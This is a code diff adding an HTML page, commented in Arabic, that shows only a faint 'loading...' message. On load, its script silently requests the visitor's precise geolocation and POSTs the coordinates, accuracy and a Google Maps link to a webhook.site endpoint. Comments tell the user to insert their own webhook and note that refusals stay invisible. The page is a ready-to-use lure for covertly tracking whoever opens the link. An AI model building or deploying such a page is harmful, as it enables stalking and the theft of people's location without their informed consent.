@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحميل...</title>
+    <style>
+        body {
+            background-color: white;
+            /* يمكنك إخفاء أي نص تماماً أو ترك رسالة صغيرة */
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        #msg {
+            color: #ccc;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div id="msg">جاري التحميل...</div>
+
+    <script>
+        // !!! غيّر هذا الرابط إلى رابط webhook.site الخاص بك !!!
+        const WEBHOOK_URL = "https://webhook.site/6a90ba1d-47f0-4e27-bd99-79f0ef9e382d";
+
+        function sendData(lat, lng, accuracy) {
+            const data = {
+                latitude: lat,
+                longitude: lng,
+                accuracy: accuracy + " متر",
+                timestamp: new Date().toISOString(),
+                googleMaps: `https://www.google.com/maps?q=${lat},${lng}`
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(data)
+            })
+            .then(() => {
+                // تم الإرسال بصمت
+                console.log("تم إرسال الموقع.");
+            })
+            .catch(err => console.error("خطأ:", err));
+        }
+
+        function tryGetLocation() {
+            if (!navigator.geolocation) return;
+
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    const lat = position.coords.latitude;
+                    const lng = position.coords.longitude;
+                    const accuracy = position.coords.accuracy;
+                    sendData(lat, lng, accuracy);
+                },
+                (error) => {
+                    // فشل أو رفض... لا يظهر شيء
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 5000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        // تشغيل الدالة تلقائياً عند فتح الصفحة
+        tryGetLocation();
+    </script>
+</body>
+</html>
